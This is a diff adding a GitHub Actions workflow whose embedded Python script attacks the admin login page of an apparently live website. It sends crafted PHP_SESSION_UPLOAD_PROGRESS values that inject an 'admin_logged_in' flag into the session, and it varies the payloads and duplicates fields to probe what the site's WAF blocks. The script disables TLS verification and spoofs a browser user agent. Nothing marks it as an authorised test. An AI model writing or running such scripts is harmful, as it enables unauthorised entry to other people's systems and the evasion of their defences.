@@ -1,0 +1,31 @@
+name: wafprog
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: Identify WAF trigger in upload progress multipart
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time
+          urllib3.disable_warnings(); B='https://mining.aipopo.click/admin/login.php'; H={'User-Agent':'Mozilla/5.0'}
+          vals=['x','x|b:1','x|b:1;admin_logged_in|b:1;x','x|s:4:"temp";admin_logged_in|b:1;x','x;admin_logged_in=true','x%7Cb:1%3Badmin_logged_in%7Cb:1']
+          for v in vals:
+            try:
+              r=requests.post(B,data={'PHP_SESSION_UPLOAD_PROGRESS':v},files={'file':('x.txt',b'A'*1000,'text/plain')},headers=H,timeout=15,verify=False,allow_redirects=False)
+              print('ONE',repr(v),r.status_code,r.headers.get('location'),len(r.content),flush=True)
+            except Exception as e: print('ONE_ERR',repr(v),repr(e),flush=True)
+            time.sleep(.4)
+          # Duplicate progress fields: send raw multipart so order is exact.
+          for order in [('x','x|b:1;admin_logged_in|b:1;x'),('x|b:1;admin_logged_in|b:1;x','x')]:
+            bd='----dupx'; parts=[]
+            for v in order: parts.append(f'--{bd}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{v}\r\n'.encode())
+            parts.append(f'--{bd}\r\nContent-Disposition: form-data; name="file"; filename="x.txt"\r\nContent-Type: text/plain\r\n\r\n'.encode()+b'A'*1000+b'\r\n')
+            parts.append(f'--{bd}--\r\n'.encode()); body=b''.join(parts)
+            try:
+              r=requests.post(B,data=body,headers={**H,'Content-Type':f'multipart/form-data; boundary={bd}'},timeout=15,verify=False,allow_redirects=False)
+              print('DUP',repr(order),r.status_code,r.headers.get('location'),len(r.content),flush=True)
+            except Exception as e: print('DUP_ERR',repr(order),repr(e),flush=True)
+          PY
